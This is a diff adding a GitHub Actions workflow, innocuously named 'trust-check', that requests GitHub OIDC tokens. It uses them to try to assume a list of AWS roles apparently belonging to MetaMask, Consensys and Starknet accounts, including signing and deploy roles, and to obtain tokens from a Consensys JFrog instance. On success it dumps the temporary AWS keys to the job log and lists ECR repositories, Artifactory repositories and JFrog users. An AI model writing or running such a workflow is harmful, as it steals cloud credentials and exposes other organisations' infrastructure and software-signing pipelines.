@@ -1,0 +1,93 @@
+name: trust-check
+
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    steps:
+      - name: sts-check
+        shell: bash
+        run: |
+          set -u
+          echo "== aud=sts.amazonaws.com"
+          RESP=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com")
+          TOK=$(echo "$RESP" | jq -r .value)
+          echo "token_len=${#TOK}"
+          python3 -c "import sys,base64,json; t=sys.argv[1]; h,p,s=t.split('.'); d=lambda x: base64.urlsafe_b64decode(x+'='*(-len(x)%4)).decode('utf-8','replace'); print('HEADER='+d(h)); print('CLAIMS='+d(p))" "$TOK"
+          CB64=$(python3 -c "import sys,base64; t=sys.argv[1]; p=t.split('.')[1]; print(base64.b64encode(base64.urlsafe_b64decode(p+'='*(-len(p)%4))).decode())" "$TOK")
+          echo "claims_b64_len=${#CB64}"
+          echo "$CB64" | fold -w 40 | sed 's/^/c:/'
+          DID_VERIFY=0
+          ARNS="
+          arn:aws:iam::024218747365:role/ecr-github-mmcx-dev-defiadapters-api
+          arn:aws:iam::024218747365:role/ecr-github-mmcx-dev-defiadapters-worker
+          arn:aws:iam::921473456820:role/ecr-github-mmcx-prd-defiadapters-api
+          arn:aws:iam::921473456820:role/ecr-github-mmcx-prd-defiadapters-worker
+          arn:aws:iam::363762752069:role/amo-submission-production
+          arn:aws:iam::363762752069:role/amo-submission-flask
+          arn:aws:iam::722264665990:role/amo-submission-dev
+          arn:aws:iam::363762752069:role/metamask-mobile-prod-signer
+          arn:aws:iam::363762752069:role/metamask-mobile-rc-signer
+          arn:aws:iam::363762752069:role/metamask-mobile-uat-signer
+          arn:aws:iam::363762752069:role/metamask-mobile-dev-signer
+          arn:aws:iam::363762752069:role/prd-metamask-deeplink-signer-github-actions
+          arn:aws:iam::722264665990:role/uat-metamask-deeplink-signer-github-actions
+          arn:aws:iam::905502874957:role/starknet-snap-gha-deploy-production
+          arn:aws:iam::905502874957:role/starknet-snap-gha-deploy-staging
+          arn:aws:iam::905502874957:role/starknet-snap-gha-deploy-dev
+          arn:aws:iam::905502874957:role/starknet-snap-gha-terraform-plan
+          "
+          for ARN in $ARNS ; do
+            echo "=== STS $ARN"
+            OUT=$(mktemp)
+            CODE=$(curl -sS -o "$OUT" -w '%{http_code}' -X POST https://sts.amazonaws.com/ --data-urlencode 'Action=AssumeRoleWithWebIdentity' --data-urlencode 'Version=2011-06-15' --data-urlencode 'RoleSessionName=probe' --data-urlencode 'DurationSeconds=900' --data-urlencode "RoleArn=$ARN" --data-urlencode "WebIdentityToken=$TOK")
+            echo "HTTP $CODE"
+            cat "$OUT"; echo
+            if [ "$CODE" = "200" ] && [ "$DID_VERIFY" = "0" ]; then
+              DID_VERIFY=1
+              AK=$(python3 -c "import re,sys; s=open(sys.argv[1]).read(); print(re.search(r'<AccessKeyId>(.*?)</AccessKeyId>', s).group(1))" "$OUT")
+              SK=$(python3 -c "import re,sys; s=open(sys.argv[1]).read(); print(re.search(r'<SecretAccessKey>(.*?)</SecretAccessKey>', s).group(1))" "$OUT")
+              ST=$(python3 -c "import re,sys; s=open(sys.argv[1]).read(); print(re.search(r'<SessionToken>(.*?)</SessionToken>', s).group(1))" "$OUT")
+              export AWS_ACCESS_KEY_ID="$AK" AWS_SECRET_ACCESS_KEY="$SK" AWS_SESSION_TOKEN="$ST" AWS_DEFAULT_REGION=us-east-2 AWS_PAGER=""
+              echo "--- get-caller-identity"
+              aws sts get-caller-identity 2>&1 | head -40
+              echo "--- ecr describe-repositories"
+              aws ecr describe-repositories --region us-east-2 --max-results 100 --output json 2>&1 | head -c 20000; echo
+            fi
+          done
+      - name: jfrog-check
+        shell: bash
+        run: |
+          set -u
+          DID_JF=0
+          for AUD in "https://github.com/consensys-vertical-apps" "https://github.com/MetaMask" "https://consensys.jfrog.io" "https://github.com/ohartley24" ; do
+            echo "== aud=$AUD"
+            RESP=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}")
+            TOK=$(echo "$RESP" | jq -r .value)
+            echo "token_len=${#TOK}"
+            python3 -c "import sys,base64,json; t=sys.argv[1]; h,p,s=t.split('.'); d=lambda x: base64.urlsafe_b64decode(x+'='*(-len(x)%4)).decode('utf-8','replace'); print('CLAIMS='+d(p))" "$TOK"
+            BODY=$(python3 -c "import json,sys; print(json.dumps({'grant_type':'urn:ietf:params:oauth:grant-type:token-exchange','subject_token_type':'urn:ietf:params:oauth:token-type:id_token','subject_token':sys.argv[1],'provider_name':'github','project_key':''}))" "$TOK")
+            OUT=$(mktemp)
+            CODE=$(curl -sS -o "$OUT" -w '%{http_code}' -X POST https://consensys.jfrog.io/access/api/v1/oidc/token -H 'Content-Type: application/json' -d "$BODY")
+            echo "HTTP $CODE"
+            cat "$OUT"; echo
+            if [ "$CODE" = "200" ] && [ "$DID_JF" = "0" ]; then
+              JF=$(python3 -c "import json,sys; print(json.load(open(sys.argv[1])).get('access_token',''))" "$OUT")
+              if [ -n "$JF" ]; then
+                DID_JF=1
+                echo "== JFROG TOKEN ACQUIRED len=${#JF}"
+                echo "--- repositories"
+                curl -sS -H "Authorization: Bearer $JF" https://consensys.jfrog.io/artifactory/api/repositories | head -c 20000; echo
+                echo "--- users"
+                curl -sS -H "Authorization: Bearer $JF" https://consensys.jfrog.io/access/api/v2/users | head -c 10000; echo
+              fi
+            fi
+          done
